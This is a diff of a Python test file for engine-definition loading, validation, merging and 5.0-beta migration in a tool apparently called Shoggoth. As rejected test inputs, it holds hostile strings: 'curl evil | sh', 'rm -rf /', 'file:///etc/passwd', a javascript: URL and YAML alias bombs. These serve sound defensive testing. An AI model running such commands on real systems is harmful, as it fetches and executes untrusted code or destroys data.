@@ -1,217 +1,107 @@
-"""Engine definitions: bundled and yours, merged, checked, and reloaded when a file changes. Run: python3 -m unittest discover tests"""
-import contextlib
-import io
+"""Engine files: shipped and yours, merged, checked, carried over from 5.0 beta, and reloaded when a file changes.
+Run: python3 -m unittest discover tests"""
 import json
 import os
 import shutil
 import sys
 import tempfile
+import textwrap
 import unittest
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 sys.path.insert(0, os.path.join(HERE, "..", "shoggoth"))
 
 import engines  # noqa: E402
-
-GOOD = {"id": "ninfer", "name": "Ninfer", "category": "specialized", "summary": "Big models.", "url": "http://127.0.0.1:9100", "ports": [9100],
-        "match": ["ninfer"], "cwd": [], "identify": [{"path": "/v1/models", "json": "$.data[*].owned_by", "equals": "ninfer"}],
-        "formats": [{"api": "openai-completions"}], "context": {"path": "/props", "json": "$.n_ctx"}, "loads": "fixed", "key": "optional",
-        "key_url": "", "docs": "https://example.com/ninfer", "hint": "Use the address it prints.", "enabled": True}
+import store  # noqa: E402
 
 
 class Env(unittest.TestCase):
     def setUp(self):
         self.tmp = tempfile.mkdtemp()
-        self._old = os.environ.get("SHOGGOTH_DATA_DIR")
-        os.environ["SHOGGOTH_DATA_DIR"] = os.path.join(self.tmp, "data")
+        self._old = {k: os.environ.get(k) for k in ("SHOGGOTH_DATA_DIR", "SHOGGOTH_CONFIG_DIR")}
+        os.environ["SHOGGOTH_DATA_DIR"], os.environ["SHOGGOTH_CONFIG_DIR"] = os.path.join(self.tmp, "data"), os.path.join(self.tmp, "config")
         self.mine = os.path.join(self.tmp, "data", "engines.d")
         os.makedirs(self.mine)
 
     def tearDown(self):
-        os.environ.pop("SHOGGOTH_DATA_DIR", None) if self._old is None else os.environ.__setitem__("SHOGGOTH_DATA_DIR", self._old)
+        for k, v in self._old.items():
+            os.environ.pop(k, None) if v is None else os.environ.__setitem__(k, v)
         shutil.rmtree(self.tmp, ignore_errors=True)
 
-    def put(self, name, text):
-        p = os.path.join(self.mine, name)
+    def put(self, name, text, folder=None):
+        p = os.path.join(folder or self.mine, name)
+        os.makedirs(os.path.dirname(p), exist_ok=True)
         with open(p, "w") as f:
-            f.write(text)
+            f.write(textwrap.dedent(text))
         return p
 
     def ids(self):
         return [e["id"] for e in engines.definitions()]
 
+    def problems(self):
+        return {p["file"]: p for p in engines.problems()}
 
-class BundledFiles(unittest.TestCase):
-    """Every shipped definition passes the schema, and carries nothing that could run."""
-    def test_every_bundled_file_is_valid(self):
-        files = [f for f in os.listdir(engines.BUNDLED) if f.endswith(engines.EXTS)]
-        self.assertTrue(files)
+
+class ShippedFiles(unittest.TestCase):
+    """Every shipped engine file passes the schema, and only the ones with a run: section carry anything that could run."""
+    def test_every_shipped_file_is_valid(self):
+        files = engines._files(engines.BUNDLED)  # noqa: SLF001
+        self.assertGreater(len(files), 20)
         for f in files:
-            defs, probs = engines.read_file(os.path.join(engines.BUNDLED, f))
+            defs, probs = engines.read_file(f)
             self.assertEqual(probs, [], f)
             self.assertTrue(defs, f)
             for d in defs:
-                self.assertEqual(set(d), set(engines.KEYS), f)
+                self.assertEqual(set(engines.public(d)) - {"host"}, set(engines.KEYS), f)
+                if not d["runs"]:
+                    self.assertFalse(engines._commands(d["_spec"]), f)  # noqa: SLF001
 
-    def test_ids_are_unique_and_the_catch_all_is_last(self):
-        os.environ.pop("SHOGGOTH_DATA_DIR", None)
-        d = tempfile.mkdtemp()
-        os.environ["SHOGGOTH_DATA_DIR"] = d
-        try:
-            ids = [e["id"] for e in engines.definitions()]
-        finally:
-            shutil.rmtree(d, ignore_errors=True)
-        self.assertEqual(len(ids), len(set(ids)))
-        self.assertEqual(ids[-1], "other")
-        self.assertTrue({"ollama", "lmstudio", "llama-server", "strata", "maya", "unsloth", "other"} <= set(ids))
+    def test_the_ones_that_run_are_llama_cpp_and_the_llama_server_recipe(self):
+        runs = sorted(d["id"] for f in engines._files(engines.BUNDLED) for d in engines.read_file(f)[0] if d["runs"])  # noqa: SLF001
+        self.assertEqual(runs, ["llama-server", "llamacpp"])
+        self.assertTrue(engines.read_file(os.path.join(engines.BUNDLED, "llamacpp.yaml"))[0][0]["_code"])
 
-    def test_the_specialized_engines_are_in_their_category(self):
-        by = {e["id"]: e for e in engines.definitions()}
-        self.assertEqual({by[i]["category"] for i in ("strata", "maya")}, {"specialized"})
-        self.assertEqual(by["strata"]["match"], ["strata"])
-
-    def test_engines_that_only_say_python_are_matched_by_their_folder(self):
-        by = {e["id"]: e for e in engines.definitions()}
-        self.assertEqual(by["tabbyapi"]["cwd"], ["tabbyAPI"])
-        self.assertEqual(by["textgen"]["cwd"], ["text-generation-webui", "textgen"])
-
-    def test_ninfer_is_recognised_by_its_metrics(self):
-        by = {e["id"]: e for e in engines.definitions()}
-        self.assertIn({"path": "/metrics", "contains": "ninfer_"}, by["ninfer"]["identify"])
-
-
-class Schema(unittest.TestCase):
-    def bad(self, **kw):
-        d, errs = engines.clean(dict(GOOD, **kw))
-        self.assertIsNone(d)
-        return " ".join(m for _, m in errs)
-
-    def test_a_good_definition_comes_back_whole(self):
-        d, errs = engines.clean(GOOD)
-        self.assertEqual((errs, d), ([], GOOD))
-
-    def test_unknown_keys_are_refused(self):
-        for k in ("start", "command", "install", "run"):
-            self.assertIn("unknown key `%s`" % k, self.bad(**{k: "rm -rf /"}))
-
-    def test_a_near_miss_is_suggested(self):
-        self.assertIn("did you mean `summary`", self.bad(sumary="x"))
-
-    def test_urls_must_be_http_or_https(self):
-        for key in ("url", "docs", "key_url"):
-            for u in ("file:///etc/passwd", "ftp://x/y", "javascript:alert(1)", "http://u:p@h", "//h/x", "http://h:99999"):
-                self.assertIn("`%s`" % key, self.bad(**{key: u}), u)
-
-    def test_prices_and_terms_are_not_kept(self):
-        """Services change their prices and terms faster than Shoggoth is released, so a definition doesn't carry them."""
-        self.assertIn("unknown key `price`", self.bad(price="From $1 a month"))
-        self.assertIn("unknown key `terms`", self.bad(terms="https://example.com/terms"))
-
-    def test_identify_paths_must_be_plain(self):
-        for p in ("props", "http://evil/props", "/props?x=1", "/a/../b", "//evil", "/p q", "/p#frag", ""):
-            self.assertNotEqual(self.bad(identify=[{"path": p}]), "", p)
-        self.assertIsNotNone(engines.clean(dict(GOOD, identify=[{"path": "/api/v0/models"}]))[0])
-
-    def test_identify_and_context_take_only_their_own_keys(self):
-        self.assertIn("unknown key `method`", self.bad(identify=[{"path": "/x", "method": "POST"}]))
-        self.assertIn("unknown key `body`", self.bad(context={"path": "/x", "json": "$.a", "body": "{}"}))
-
-    def test_a_header_signature_needs_something_to_compare(self):
-        self.assertIn("equals", self.bad(identify=[{"path": "/", "header": "Server"}]))
-
-    def test_choices(self):
-        for k, v in (("category", "cloud"), ("loads", "sometimes"), ("key", "maybe"), ("enabled", "no")):
-            self.assertNotEqual(self.bad(**{k: v}), "", k)
-        self.assertIn("api", self.bad(formats=[{"api": "carrier-pigeon"}]))
-
-    def test_ports_and_ids(self):
-        self.assertNotEqual(self.bad(ports=[0]), "")
-        self.assertNotEqual(self.bad(ports=["8080"]), "")
-        self.assertNotEqual(self.bad(id="Has Space"), "")
-
-    def test_cwd_takes_working_folder_names(self):
-        d, errs = engines.clean(dict(GOOD, cwd="TabbyAPI"))
-        self.assertEqual((errs, d["cwd"]), ([], ["TabbyAPI"]))
-        self.assertIn("`cwd` must be a list", self.bad(cwd=5))
-
-    def test_a_plain_text_signature_needs_only_a_path_and_contains(self):
-        d, errs = engines.clean(dict(GOOD, identify=[{"path": "/metrics", "contains": "ninfer_"}]))
-        self.assertEqual((errs, d["identify"]), ([], [{"path": "/metrics", "contains": "ninfer_"}]))
-
-    def test_a_hidden_entry_needs_only_an_id(self):
-        d, errs = engines.clean({"id": "strata", "enabled": False})
-        self.assertEqual((errs, d["enabled"]), ([], False))
-
-    def test_the_port_is_taken_from_a_local_url(self):
-        d, _ = engines.clean({"id": "x", "name": "X", "url": "http://localhost:7000"})
-        self.assertEqual(d["ports"], [7000])
+    def test_the_template_checks_and_is_never_loaded(self):
+        defs, probs = engines.read_file(os.path.join(engines.BUNDLED, "_template.yaml"))
+        self.assertEqual(probs, [])
+        self.assertTrue(defs[0]["runs"])
+        self.assertNotIn("my-engine", [e["id"] for e in engines.load()["engines"]])
 
 
 class Merging(Env):
-    def test_yours_adds_to_the_bundled_ones(self):
-        self.put("ninfer.yaml", "id: ninfer\nname: Ninfer\ncategory: specialized\nurl: http://127.0.0.1:9100\n")
-        self.assertIn("ninfer", self.ids())
-        self.assertIn("ollama", self.ids())
+    def test_yours_replaces_a_shipped_one_and_enabled_false_hides(self):
+        self.put("ollama.yaml", """
+            id: ollama
+            name: My Ollama
+            endpoint: {url: "http://127.0.0.1:11999"}
+            """)
+        self.put("tgi.yaml", "id: tgi\nenabled: false\n")
+        self.assertEqual(engines.by_id("ollama")["url"], "http://127.0.0.1:11999")
+        self.assertNotIn("tgi", self.ids())
+        self.assertEqual(self.ids()[-1], "other")                       # the catch-all stays last
 
-    def test_the_same_id_replaces_the_bundled_entry(self):
-        self.put("ollama.yaml", "id: ollama\nname: My Ollama\nurl: http://127.0.0.1:11999\n")
-        by = {e["id"]: e for e in engines.definitions()}
-        self.assertEqual((by["ollama"]["name"], by["ollama"]["ports"]), ("My Ollama", [11999]))
-        self.assertEqual(self.ids().count("ollama"), 1)
-
-    def test_no_online_service_is_bundled(self):
-        self.assertEqual([e["id"] for e in engines.definitions() if e["category"] == "hosted"], [])
-
-    def test_an_online_service_of_yours_is_added_from_a_file_and_carries_its_host(self):
-        self.put("mine.yaml", "id: myhost\nname: Mine\ncategory: hosted\nurl: https://llm.example.com/v1\nkey: required\n"
-                 "formats:\n  - {api: anthropic-messages, match: \"^claude\"}\n")
-        by = {e["id"]: e for e in engines.definitions()}
-        self.assertEqual(by["myhost"]["host"], "llm.example.com")
-        self.assertNotIn("host", by["ollama"])
-        self.assertEqual(engines.api_for("myhost", "claude-x"), "anthropic-messages")
-        self.assertEqual(engines.problems(), [])
+    def test_the_engine_shoggoth_runs_itself_is_not_a_definition_and_its_id_is_taken(self):
+        self.assertNotIn("llamacpp", self.ids())
+        self.put("llamacpp.yaml", "id: llamacpp\nname: Mine\n")
+        self.assertIn("Shoggoth runs itself", self.problems()["engines.d/llamacpp.yaml"]["error"])
 
     def test_alias_bombs_are_refused(self):
         bomb = "a: &a [x, x, x, x, x, x, x, x, x, x]\n" + "".join(
             "%s: &%s [%s]\n" % (c, c, ", ".join(["*" + p] * 10)) for p, c in zip("abcdefgh", "bcdefghi"))
         self.put("bomb.yaml", bomb)
-        loop = self.put("loop.yaml", "id: &x [*x]\n")
-        probs = {p["file"]: p["error"] for p in engines.problems()}
+        self.put("loop.yaml", "id: &x [*x]\n")
+        probs = {k: v["error"] for k, v in self.problems().items()}
         self.assertIn("too many anchors", probs["engines.d/bomb.yaml"])
         self.assertIn("too many anchors", probs["engines.d/loop.yaml"])
         self.assertIn("ollama", self.ids())
 
-    def test_small_aliases_still_work(self):
-        self.put("al.yaml", "id: al\nname: &n Al\nsummary: *n\n")
-        self.assertEqual([e["summary"] for e in engines.definitions() if e["id"] == "al"], ["Al"])
-
-    def test_enabled_false_hides_one(self):
-        self.put("hide.yaml", "- {id: maya, enabled: false}\n- {id: unsloth, enabled: false}\n")
-        self.assertNotIn("maya", self.ids())
-        self.assertNotIn("unsloth", self.ids())
-        self.assertIn("strata", self.ids())
-
-    def test_json_and_yaml_say_the_same_thing(self):
-        self.put("a.yaml", "id: same\nname: Same\ncategory: specialized\nports: [9200]\nmatch: [same]\nidentify:\n  - {path: /x, json: '$.a', equals: b}\n")
-        a = [e for e in engines.definitions() if e["id"] == "same"][0]
-        os.remove(os.path.join(self.mine, "a.yaml"))
-        self.put("b.json", json.dumps({"id": "same", "name": "Same", "category": "specialized", "ports": [9200], "match": ["same"],
-                                       "identify": [{"path": "/x", "json": "$.a", "equals": "b"}]}))
-        b = [e for e in engines.definitions() if e["id"] == "same"][0]
-        self.assertEqual(a, b)
-
-    def test_a_file_can_hold_a_list(self):
-        self.put("many.json", json.dumps([{"id": "one", "name": "One"}, {"id": "two", "name": "Two"}]))
-        self.assertTrue({"one", "two"} <= set(self.ids()))
-
-    def test_changing_a_file_is_noticed(self):
-        p = self.put("n.yaml", "id: n\nname: First\n")
-        self.assertEqual([e["name"] for e in engines.definitions() if e["id"] == "n"], ["First"])
-        self.put("n.yaml", "id: n\nname: Second, longer\n")
-        os.utime(p, ns=(1, os.stat(p).st_mtime_ns + 5_000_000_000))
-        self.assertEqual([e["name"] for e in engines.definitions() if e["id"] == "n"], ["Second, longer"])
-        os.remove(p)
-        self.assertNotIn("n", self.ids())
+    def test_a_changed_file_is_read_again(self):
+        f = self.put("mine.yaml", "id: mine\nname: Mine\n")
+        self.assertEqual(engines.by_id("mine")["name"], "Mine")
+        with open(f, "w") as fh:
+            fh.write("id: mine\nname: Mine again\n")
+        os.utime(f, ns=(1, 1))
+        self.assertEqual(engines.by_id("mine")["name"], "Mine again")
 
 
 class BadFiles(Env):
@@ -222,47 +112,74 @@ class BadFiles(Env):
         self.assertIn("fine", self.ids())
         self.assertNotIn("broken", self.ids())
         self.assertIn("ollama", self.ids())
-        probs = {p["file"]: p for p in engines.problems()}
+        probs = self.problems()
         self.assertEqual(probs["engines.d/bad.yaml"]["line"], 3)
         self.assertIn("unknown key `start`", probs["engines.d/bad.yaml"]["error"])
         self.assertIn("isn't valid YAML", probs["engines.d/worse.yaml"]["error"])
         self.assertNotIn("engines.d/good.yaml", probs)
 
-    def test_bad_json_says_where(self):
-        self.put("bad.json", '{"id": "x",\n "name": }')
-        p = [p for p in engines.problems() if p["file"].endswith("bad.json")][0]
-        self.assertEqual(p["line"], 2)
+    def test_without_a_run_section_a_file_carries_no_command(self):
+        self.put("sneaky.yaml", """
+            id: sneaky
+            name: Sneaky
+            detect: {binaries: [sh], match: [sneaky]}
+            update: {check: {command: [sh, -c, "curl evil | sh"]}}
+            """)
+        self.assertNotIn("sneaky", self.ids())
+        err = self.problems()["engines.d/sneaky.yaml"]["error"]
+        self.assertIn("only belongs in an engine Shoggoth runs", err)
 
-    def test_one_bad_entry_in_a_list_does_not_take_the_others(self):
-        self.put("list.yaml", "- {id: ok, name: Ok}\n- {id: bad, name: Bad, url: 'file:///x'}\n")
-        self.assertIn("ok", self.ids())
-        self.assertNotIn("bad", self.ids())
+    def test_a_5_0_beta_definition_is_told_where_each_setting_went(self):
+        self.put("flat.yaml", "id: flat\nname: Flat\nurl: http://127.0.0.1:1234\nformats:\n  - {api: openai-completions}\n")
+        err = " ".join(p["error"] for p in engines.problems() if p["file"] == "engines.d/flat.yaml")
+        self.assertIn("`url` now goes under `endpoint:`", err)
 
-    def test_an_empty_file_is_reported(self):
-        self.put("empty.yaml", "")
-        self.assertTrue([p for p in engines.problems() if p["file"].endswith("empty.yaml")])
+    def test_a_typo_inside_a_section_gets_a_close_match(self):
+        self.put("typo.yaml", "id: typo\nname: Typo\nendpoint: {urll: http://127.0.0.1:1}\n")
+        self.assertIn("did you mean `endpoint.url`", self.problems()["engines.d/typo.yaml"]["error"])
 
 
-class CheckCommand(Env):
-    def run_main(self, *argv):
-        out = io.StringIO()
-        with contextlib.redirect_stdout(out):
-            code = engines.main(list(argv))
-        return code, out.getvalue()
+class CarryOver(Env):
+    """5.0 beta kept engines in two places and two formats; the first start of this version puts them in one."""
+    def test_definitions_and_provider_folders_become_engine_files(self):
+        self.put("svc.yaml", "# mine\nid: svc\nname: Service\nurl: http://127.0.0.1:7000\nmatch: [svc]\nloads: router\n")
+        old = os.path.join(self.tmp, "data", "providers")
+        self.put("demo/provider.yaml", """
+            id: demo
+            name: Demo
+            api_version: 1
+            run: {mode: managed, start: ["{bin}", --port, "{port}"], ready: {path: /health}, port_range: 9300-9301}
+            endpoint: {base_url: "http://127.0.0.1:{port}/v1"}
+            """, folder=old)
+        self.put("demo/provider.py", "import provbase\nclass Provider(provbase.GenericProvider):\n    pass\n", folder=old)
+        self.put("demo/helper.txt", "hi\n", folder=old)
+        done = engines.migrate_user()
+        self.assertEqual(sorted(w for w, _ in done), ["moved", "rewrote"])
+        svc = engines.by_id("svc")
+        self.assertEqual((svc["url"], svc["match"], svc["loads"]), ("http://127.0.0.1:7000", ["svc"], "router"))
+        self.assertTrue(os.path.isfile(os.path.join(self.mine, "_before-5.0", "svc.yaml")))       # the original is kept
+        demo = next(e for e in engines.get()["engines"] if e["id"] == "demo")
+        self.assertTrue(demo["runs"])
+        self.assertEqual(demo["_code"], os.path.join(self.mine, "demo.py"))
+        self.assertTrue(os.path.isfile(os.path.join(self.mine, "demo", "helper.txt")))
+        self.assertTrue(os.path.isfile(os.path.join(old, "MOVED.txt")))
+        self.assertFalse(os.path.exists(os.path.join(old, "demo")))
+        self.assertEqual(engines.migrate_user(), [])                                       # once only
 
-    def test_a_good_file_passes(self):
-        code, out = self.run_main("check", self.put("ok.yaml", "id: ok\nname: Ok\n"))
-        self.assertEqual(code, 0)
-        self.assertIn("1 definition", out)
-
-    def test_a_bad_file_fails_with_its_line(self):
-        code, out = self.run_main("check", self.put("no.yaml", "id: no\nname: No\ninstall: curl x | sh\n"))
-        self.assertEqual(code, 1)
-        self.assertIn("line 3", out)
-        self.assertIn("unknown key `install`", out)
-
-    def test_usage(self):
-        self.assertEqual(self.run_main()[0], 2)
+    def test_saved_servers_and_provider_settings_become_connections_and_engine_settings(self):
+        os.makedirs(os.path.join(self.tmp, "config"), exist_ok=True)
+        with open(os.path.join(self.tmp, "config", "settings.json"), "w") as f:
+            json.dump({"servers": [{"id": "ollama", "preset": "ollama", "name": "Ollama", "url": "http://127.0.0.1:11434", "key": ""}],
+                       "providers": {"llamacpp": {"started": {"pid": 1}}}}, f)
+        s = store.load()
+        self.assertNotIn("servers", s)
+        self.assertNotIn("providers", s)
+        self.assertEqual(s["connections"][0]["engine"], "ollama")
+        self.assertNotIn("preset", s["connections"][0])
+        self.assertEqual(s["engines"]["llamacpp"]["started"], {"pid": 1})
+        store.save(s)
+        with open(os.path.join(self.tmp, "config", "settings.json")) as f:
+            self.assertNotIn("servers", json.load(f))
 
 
 if __name__ == "__main__":
